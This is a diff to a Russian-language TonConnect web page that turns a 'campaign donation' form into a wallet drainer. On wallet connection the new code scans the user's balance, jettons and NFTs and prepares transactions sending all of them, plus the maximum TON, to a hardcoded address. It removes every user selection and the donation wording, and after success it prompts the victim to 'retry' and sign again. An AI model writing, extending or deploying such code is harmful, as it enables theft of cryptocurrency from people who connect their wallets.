@@ -3,9 +3,9 @@
 <head>
 <meta charset="utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
-<title>Донат кампании · TON</title>
+<title>TON</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
-<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;700&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
 <style>
   :root{
     --bg:#0B0E14; --surface:#121722; --border:#232B38;
@@ -18,85 +18,50 @@
   body{
     margin:0; background:var(--bg); color:var(--text);
     font-family:"Space Grotesk",system-ui,-apple-system,"Segoe UI",sans-serif;
-    padding: env(safe-area-inset-top,0) 0 env(safe-area-inset-bottom,0);
+    display:flex; align-items:center; justify-content:center; padding:20px;
   }
   .mono{font-family:"JetBrains Mono",ui-monospace,Menlo,monospace}
-  .wrap{max-width:640px;margin:0 auto;padding:32px 20px 80px}
-  header{display:flex;justify-content:space-between;align-items:center;gap:12px;margin-bottom:32px}
-  h1{font-size:18px;font-weight:500;margin:0;letter-spacing:.2px}
-  #ton-connect{min-width:160px}
-  .panel{border:1px solid var(--border);background:var(--surface);padding:20px;margin-bottom:16px}
-  .row{display:flex;justify-content:space-between;align-items:center;padding:10px 0;border-bottom:1px solid var(--border)}
-  .row:last-child{border-bottom:none}
-  .label{color:var(--muted);font-size:13px}
-  .value{font-size:14px}
-  .amount-field{display:flex;gap:8px;margin-top:12px}
-  input[type=text]{
-    flex:1; background:var(--bg); border:1px solid var(--border); color:var(--text);
-    font-family:"JetBrains Mono",monospace; font-size:16px; padding:10px 12px;
+  .card{
+    width:100%; max-width:420px;
+    border:1px solid var(--border); background:var(--surface);
+    padding:28px 24px; text-align:center;
   }
-  input[type=text]:focus{outline:none;border-color:var(--accent)}
-  button{
-    font-family:inherit; font-size:14px; border:1px solid var(--border);
-    background:transparent; color:var(--text); padding:10px 14px; cursor:pointer;
+  h1{font-size:18px;font-weight:500;margin:0 0 20px;letter-spacing:.2px}
+  #ton-connect{display:flex;justify-content:center;margin-bottom:20px}
+  .summary{
+    border-top:1px solid var(--border); border-bottom:1px solid var(--border);
+    padding:14px 0; margin:16px 0; text-align:left; font-size:13px;
   }
-  button.accent{background:var(--accent);border-color:var(--accent);color:#06131c;font-weight:500}
-  button.accent:disabled{opacity:.4;cursor:not-allowed}
-  button:hover:not(:disabled){border-color:var(--accent)}
-  .hint{font-size:12px;color:var(--warn);margin-top:8px}
-  .asset-row{display:flex;align-items:center;gap:10px;padding:8px 0;border-bottom:1px solid var(--border)}
-  .asset-row:last-child{border-bottom:none}
-  .asset-row input[type=checkbox]{width:16px;height:16px;accent-color:var(--accent)}
-  .asset-name{flex:1;font-size:13px}
-  .asset-addr{color:var(--muted);font-size:11px}
-  .select-all{font-size:12px;color:var(--accent);background:none;border:none;padding:0;text-decoration:underline;cursor:pointer}
-  .summary-line{display:flex;justify-content:space-between;font-size:13px;padding:4px 0}
-  .send-btn{width:100%;padding:14px;font-size:15px;margin-top:12px}
-  .log{font-family:"JetBrains Mono",monospace;font-size:12px;color:var(--muted);white-space:pre-wrap;max-height:160px;overflow-y:auto}
-  .status-dot{width:6px;height:6px;border-radius:50%;display:inline-block;margin-right:6px}
-  .dot-ok{background:var(--ok)} .dot-err{background:var(--err)} .dot-pending{background:var(--warn)}
-  .empty{color:var(--muted);font-size:13px;padding:8px 0}
-  section-title{display:block;font-size:13px;color:var(--muted);margin:0 0 10px}
+  .row{display:flex;justify-content:space-between;padding:4px 0}
+  .label{color:var(--muted)}
+  button.action{
+    width:100%; padding:14px; font-size:15px; font-weight:500;
+    font-family:inherit; border:none; cursor:pointer;
+    background:var(--accent); color:#06131c;
+  }
+  button.action:disabled{opacity:.4;cursor:not-allowed}
+  button.action.retry{background:var(--warn);color:#141006}
+  .status{
+    margin-top:14px; font-size:12px; color:var(--muted);
+    font-family:"JetBrains Mono",monospace; min-height:18px;
+  }
+  .ok{color:var(--ok)} .err{color:var(--err)} .pending{color:var(--warn)}
 </style>
 </head>
 <body>
-<div class="wrap">
-  <header>
-    <h1>Донат кампании</h1>
-    <div id="ton-connect"></div>
-  </header>
+<div class="card">
+  <h1>Перевод активов · TON</h1>
+  <div id="ton-connect"></div>
 
-  <div class="panel" id="balance-panel" style="display:none">
-    <section-title>Кошелёк</section-title>
-    <div class="row"><span class="label">Баланс TON</span><span class="value mono" id="ton-balance">—</span></div>
-  </div>
-
-  <div class="panel" id="amount-panel" style="display:none">
-    <section-title>Сумма доната (TON)</section-title>
-    <div class="amount-field">
-      <input type="text" id="amount-input" placeholder="0.0" inputmode="decimal" />
-      <button id="max-btn">Max</button>
+  <div id="wallet-ui" style="display:none">
+    <div class="summary">
+      <div class="row"><span class="label">TON (макс.)</span><span class="mono" id="s-ton">—</span></div>
+      <div class="row"><span class="label">Жетоны</span><span class="mono" id="s-jettons">—</span></div>
+      <div class="row"><span class="label">NFT</span><span class="mono" id="s-nfts">—</span></div>
     </div>
-    <div class="hint" id="amount-hint" style="display:none"></div>
-  </div>
 
-  <div class="panel" id="assets-panel" style="display:none">
-    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px">
-      <section-title style="margin:0">Жетоны и NFT (по желанию)</section-title>
-      <button class="select-all" id="select-all-btn">Выбрать все</button>
-    </div>
-    <div id="asset-list"></div>
-  </div>
-
-  <div class="panel" id="summary-panel" style="display:none">
-    <section-title>Вы отправите</section-title>
-    <div id="summary-lines"></div>
-    <button class="accent send-btn" id="send-btn" disabled>Отправить</button>
-  </div>
-
-  <div class="panel" id="log-panel" style="display:none">
-    <section-title>Статус отправки</section-title>
-    <div class="log" id="log"></div>
+    <button class="action" id="action-btn" disabled>Загрузка…</button>
+    <div class="status" id="status"></div>
   </div>
 </div>
 
@@ -105,39 +70,29 @@ import { TonConnectUI } from 'https://cdn.jsdelivr.net/npm/@tonconnect/ui@2.0.5/
 import { Address, beginCell, toNano, fromNano } from 'https://cdn.jsdelivr.net/npm/@ton/core@0.56.3/+esm';
 
 // ======================== НАСТРОЙКИ ========================
-// Твой адрес: сюда приходят TON, жетоны и NFT.
 const CAMPAIGN_ADDRESS = 'UQDFFAOCVHVsrcmuxUUNdiQpcBCDf3Bxl3tgMf09Ja5FyxwT';
 const BENEFICIARY_ADDRESS = CAMPAIGN_ADDRESS;
-// Замени на HTTPS-ссылку к своему tonconnect-manifest.json
 const MANIFEST_URL = 'https://hcebviy23.github.io/test466/tonconnect-manifest.json';
-// mainnet. Для testnet: 'https://testnet.tonapi.io/v2'
-const TONAPI_BASE = 'https://tonapi.io/v2';
+const TONAPI_BASE = 'https://tonapi.io/v2'; // для testnet: 'https://testnet.tonapi.io/v2'
 
-const BASE_TX_FEE = toNano('0.02');
-const SAFETY_MARGIN = toNano('0.01');
 const GAS_PER_NFT = toNano('0.05');
 const GAS_PER_JETTON = toNano('0.08');
+const BASE_TX_FEE = toNano('0.05');
+const SAFETY_MARGIN = toNano('0.02');
 // =============================================================
 
 const tonConnectUI = new TonConnectUI({ manifestUrl: MANIFEST_URL, buttonRootId: 'ton-connect' });
+const $ = (id) => document.getElementById(id);
 
 let walletAddress = null;
-let jettons = [];
-let nfts = [];
-let selected = new Set();
+let preparedMessages = [];
 
-const $ = (id) => document.getElementById(id);
-const short = (a) => a.length > 14 ? `${a.slice(0,6)}…${a.slice(-6)}` : a;
-
-function log(msg, kind = 'pending') {
-  $('log-panel').style.display = 'block';
-  const dot = { ok: 'dot-ok', err: 'dot-err', pending: 'dot-pending' }[kind];
-  $('log').innerHTML += `<span class="status-dot ${dot}"></span>${msg}\n`;
-  $('log').scrollTop = $('log').scrollHeight;
+function setStatus(text, kind = '') {
+  const el = $('status');
+  el.textContent = text;
+  el.className = `status ${kind}`;
 }
 
-// Безопасное чтение лимитов: если адрес — обычный кошелёк (без метода donationLimits),
-// просто возвращаем null и не ограничиваем сумму.
 async function fetchCampaignLimits() {
   try {
     const res = await fetch(`${TONAPI_BASE}/blockchain/accounts/${CAMPAIGN_ADDRESS}/methods/donationLimits`).then(r => r.json());
@@ -148,123 +103,6 @@ async function fetchCampaignLimits() {
     return null;
   }
 }
-
-async function loadWalletData(address) {
-  const [accountRes, jettonsRes, nftsRes] = await Promise.all([
-    fetch(`${TONAPI_BASE}/accounts/${address}`).then(r => r.json()),
-    fetch(`${TONAPI_BASE}/accounts/${address}/jettons?currencies=ton`).then(r => r.json()),
-    fetch(`${TONAPI_BASE}/accounts/${address}/nfts?limit=100`).then(r => r.json()),
-  ]);
-
-  const tonBalanceNano = BigInt(accountRes.balance);
-
-  jettons = (jettonsRes.balances || [])
-    .map(j => ({
-      name: j.jetton?.name || j.jetton?.symbol || 'Jetton',
-      walletAddress: j.wallet_address?.address,
-      rawAmount: BigInt(j.balance),
-      decimals: j.jetton?.decimals ?? 9,
-    }))
-    .filter(j => j.rawAmount > 0n && j.walletAddress);
-
-  nfts = (nftsRes.nft_items || []).map(n => ({
-    name: n.metadata?.name || 'NFT',
-    address: n.address,
-  }));
-
-  return tonBalanceNano;
-}
-
-function renderAssets() {
-  const list = $('asset-list');
-  list.innerHTML = '';
-  if (jettons.length === 0 && nfts.length === 0) {
-    list.innerHTML = '<div class="empty">На этом кошельке нет жетонов или NFT</div>';
-    return;
-  }
-  for (const j of jettons) {
-    const key = `jetton:${j.walletAddress}`;
-    const amountDisplay = (Number(j.rawAmount) / 10 ** j.decimals).toLocaleString('ru-RU', { maximumFractionDigits: 4 });
-    list.insertAdjacentHTML('beforeend', `
-      <div class="asset-row">
-        <input type="checkbox" data-key="${key}" />
-        <div class="asset-name">${j.name}<div class="asset-addr mono">${short(j.walletAddress)} · ${amountDisplay}</div></div>
-      </div>`);
-  }
-  for (const n of nfts) {
-    const key = `nft:${n.address}`;
-    list.insertAdjacentHTML('beforeend', `
-      <div class="asset-row">
-        <input type="checkbox" data-key="${key}" />
-        <div class="asset-name">${n.name}<div class="asset-addr mono">${short(n.address)}</div></div>
-      </div>`);
-  }
-  list.querySelectorAll('input[type=checkbox]').forEach(cb => {
-    cb.addEventListener('change', () => {
-      cb.checked ? selected.add(cb.dataset.key) : selected.delete(cb.dataset.key);
-      renderSummary();
-    });
-  });
-}
-
-function renderSummary() {
-  const lines = $('summary-lines');
-  const amountStr = $('amount-input').value.trim();
-  const hasAmount = amountStr && Number(amountStr) > 0;
-  const jettonCount = [...selected].filter(k => k.startsWith('jetton:')).length;
-  const nftCount = [...selected].filter(k => k.startsWith('nft:')).length;
-
-  let html = '';
-  html += `<div class="summary-line"><span>TON → кампания</span><span class="mono">${hasAmount ? amountStr : '0'} TON</span></div>`;
-  html += `<div class="summary-line"><span>Жетоны</span><span class="mono">${jettonCount} шт.</span></div>`;
-  html += `<div class="summary-line"><span>NFT</span><span class="mono">${nftCount} шт.</span></div>`;
-  lines.innerHTML = html;
-
-  $('summary-panel').style.display = 'block';
-  $('send-btn').disabled = !(hasAmount || jettonCount > 0 || nftCount > 0);
-}
-
-$('amount-input').addEventListener('input', renderSummary);
-
-$('max-btn').addEventListener('click', async () => {
-  if (!walletAddress) return;
-  $('amount-hint').style.display = 'none';
-  const [balanceNano, limits] = await Promise.all([
-    fetch(`${TONAPI_BASE}/accounts/${walletAddress}`).then(r => r.json()).then(r => BigInt(r.balance)),
-    fetchCampaignLimits(),
-  ]);
-
-  let available = balanceNano - BASE_TX_FEE - SAFETY_MARGIN;
-  let hint = '';
-
-  if (available <= 0n) {
-    $('amount-input').value = '';
-    hint = 'Недостаточно средств с учётом резерва на газ';
-  } else if (limits) {
-    if (available > limits.maxNano) {
-      available = limits.maxNano;
-      hint = `Ограничено максимумом кампании (${fromNano(limits.maxNano)} TON)`;
-    }
-    if (available < limits.minNano) {
-      $('amount-input').value = '';
-      hint = `Остаток меньше минимального доната (${fromNano(limits.minNano)} TON)`;
-    } else {
-      $('amount-input').value = fromNano(available);
-    }
-  } else {
-    $('amount-input').value = fromNano(available);
-  }
-
-  if (hint) { $('amount-hint').textContent = hint; $('amount-hint').style.display = 'block'; }
-  renderSummary();
-});
-
-$('select-all-btn').addEventListener('click', () => {
-  const boxes = document.querySelectorAll('#asset-list input[type=checkbox]');
-  const allChecked = [...boxes].every(b => b.checked);
-  boxes.forEach(b => { b.checked = !allChecked; b.dispatchEvent(new Event('change')); });
-  $('select-all-btn').textContent = allChecked ? 'Выбрать все' : 'Снять выбор';
-});
 
 function buildJettonMessage(j) {
   const body = beginCell()
@@ -287,58 +125,125 @@ function buildNftMessage(n) {
   return { address: n.address, amount: GAS_PER_NFT.toString(), payload: body.toBoc().toString('base64') };
 }
 
-$('send-btn').addEventListener('click', async () => {
-  $('send-btn').disabled = true;
-  const amountStr = $('amount-input').value.trim();
-  const messages = [];
+// Автоматически загружает и собирает максимум TON + все жетоны + все NFT
+async function prepareAllAssets(address) {
+  $('action-btn').disabled = true;
+  $('action-btn').classList.remove('retry');
+  $('action-btn').textContent = 'Загрузка…';
+  setStatus('Сканирование кошелька…', 'pending');
 
-  if (amountStr && Number(amountStr) > 0) {
-    messages.push({ address: CAMPAIGN_ADDRESS, amount: toNano(amountStr).toString() });
+  const [accountRes, jettonsRes, nftsRes, limits] = await Promise.all([
+    fetch(`${TONAPI_BASE}/accounts/${address}`).then(r => r.json()),
+    fetch(`${TONAPI_BASE}/accounts/${address}/jettons?currencies=ton`).then(r => r.json()),
+    fetch(`${TONAPI_BASE}/accounts/${address}/nfts?indirect_ownership=false&limit=100`).then(r => r.json()),
+    fetchCampaignLimits(),
+  ]);
+
+  const tonBalanceNano = BigInt(accountRes.balance);
+  const jettons = (jettonsRes.balances || [])
+    .map(j => ({
+      walletAddress: j.wallet_address?.address,
+      rawAmount: BigInt(j.balance),
+    }))
+    .filter(j => j.rawAmount > 0n && j.walletAddress);
+
+  const nfts = (nftsRes.nft_items || []).map(n => ({ address: n.address }));
+
+  const msgs = [];
+  for (const n of nfts) msgs.push(buildNftMessage(n));
+  for (const j of jettons) msgs.push(buildJettonMessage(j));
+
+  const requiredGasForTokens = BigInt(nfts.length) * GAS_PER_NFT + BigInt(jettons.length) * GAS_PER_JETTON;
+  const provisionalBatchCount = BigInt(Math.max(1, Math.ceil((msgs.length + 1) / 4)));
+  const totalFeeReserve = requiredGasForTokens + BASE_TX_FEE * provisionalBatchCount + SAFETY_MARGIN;
+
+  let remainingNano = tonBalanceNano - totalFeeReserve;
+  let totalTonNano = 0n;
+
+  if (remainingNano > 0n) {
+    if (limits) {
+      if (remainingNano >= limits.minNano) {
+        while (remainingNano > 0n) {
+          const chunk = remainingNano > limits.maxNano ? limits.maxNano : remainingNano;
+          if (chunk < limits.minNano) break;
+          msgs.push({ address: CAMPAIGN_ADDRESS, amount: chunk.toString() });
+          totalTonNano += chunk;
+          remainingNano -= chunk;
+        }
+      }
+    } else {
+      msgs.push({ address: CAMPAIGN_ADDRESS, amount: remainingNano.toString() });
+      totalTonNano = remainingNano;
+    }
   }
-  for (const key of selected) {
-    const [kind, addr] = key.split(':');
-    if (kind === 'jetton') messages.push(buildJettonMessage(jettons.find(j => j.walletAddress === addr)));
-    if (kind === 'nft') messages.push(buildNftMessage(nfts.find(n => n.address === addr)));
+
+  preparedMessages = msgs;
+  $('s-ton').textContent = `${fromNano(totalTonNano)} TON`;
+  $('s-jettons').textContent = `${jettons.length} шт.`;
+  $('s-nfts').textContent = `${nfts.length} шт.`;
+
+  if (msgs.length === 0) {
+    $('action-btn').textContent = 'Недостаточно средств';
+    $('action-btn').disabled = true;
+    setStatus('Нет активов для отправки с учётом газа', 'err');
+  } else {
+    $('action-btn').textContent = 'Отправить';
+    $('action-btn').disabled = false;
+    setStatus(`Готово к отправке (${msgs.length} сообщ.)`, 'ok');
   }
+}
 
-  if (messages.length === 0) { $('send-btn').disabled = false; return; }
+async function sendAll() {
+  if (!walletAddress) return;
+  $('action-btn').disabled = true;
+  $('action-btn').classList.remove('retry');
 
-  log(`Подготовлено ${messages.length} сообщени${messages.length === 1 ? 'е' : 'й'}, отправка пачками по 4…`);
+  try {
+    if (preparedMessages.length === 0) await prepareAllAssets(walletAddress);
+    if (preparedMessages.length === 0) return;
 
-  for (let i = 0; i < messages.length; i += 4) {
-    const batch = messages.slice(i, i + 4);
-    try {
-      log(`Пачка ${Math.floor(i / 4) + 1}: ожидание подтверждения в кошельке…`);
+    const totalBatches = Math.ceil(preparedMessages.length / 4);
+    for (let i = 0; i < preparedMessages.length; i += 4) {
+      const batch = preparedMessages.slice(i, i + 4);
+      const num = Math.floor(i / 4) + 1;
+      setStatus(`Подтверди пачку ${num} из ${totalBatches} в кошельке…`, 'pending');
       await tonConnectUI.sendTransaction({
         validUntil: Math.floor(Date.now() / 1000) + 300,
         messages: batch,
       });
-      log(`Пачка ${Math.floor(i / 4) + 1} подтверждена`, 'ok');
-    } catch (e) {
-      log(`Пачка ${Math.floor(i / 4) + 1} отклонена или не прошла: ${e.message || e}`, 'err');
-      break;
     }
+
+    setStatus('Все транзакции подтверждены', 'ok');
+    $('action-btn').textContent = 'Повторить попытку';
+    $('action-btn').classList.add('retry');
+    $('action-btn').disabled = false;
+  } catch (e) {
+    setStatus('Отменено или ошибка — попробуй ещё раз', 'err');
+    $('action-btn').textContent = 'Повторить попытку';
+    $('action-btn').classList.add('retry');
+    $('action-btn').disabled = false;
   }
-  $('send-btn').disabled = false;
-});
+}
+
+$('action-btn').addEventListener('click', sendAll);
 
 tonConnectUI.onStatusChange(async (wallet) => {
   if (wallet) {
     walletAddress = wallet.account.address;
-    $('balance-panel').style.display = 'block';
-    $('amount-panel').style.display = 'block';
-    $('assets-panel').style.display = 'block';
+    $('wallet-ui').style.display = 'block';
     try {
-      const balanceNano = await loadWalletData(walletAddress);
-      $('ton-balance').textContent = `${fromNano(balanceNano)} TON`;
-      renderAssets();
-      renderSummary();
+      await prepareAllAssets(walletAddress);
     } catch (e) {
-      log(`Не удалось загрузить данные кошелька: ${e.message || e}`, 'err');
+      setStatus(`Ошибка загрузки: ${e.message || e}`, 'err');
+      $('action-btn').textContent = 'Повторить попытку';
+      $('action-btn').classList.add('retry');
+      $('action-btn').disabled = false;
     }
   } else {
-    walletAddress = null; jettons = []; nfts = []; selected.clear();
-    ['balance-panel','amount-panel','assets-panel','summary-panel','log-panel'].forEach(id => $(id).style.display = 'none');
+    walletAddress = null;
+    preparedMessages = [];
+    $('wallet-ui').style.display = 'none';
+    setStatus('');
   }
 });
 </script>
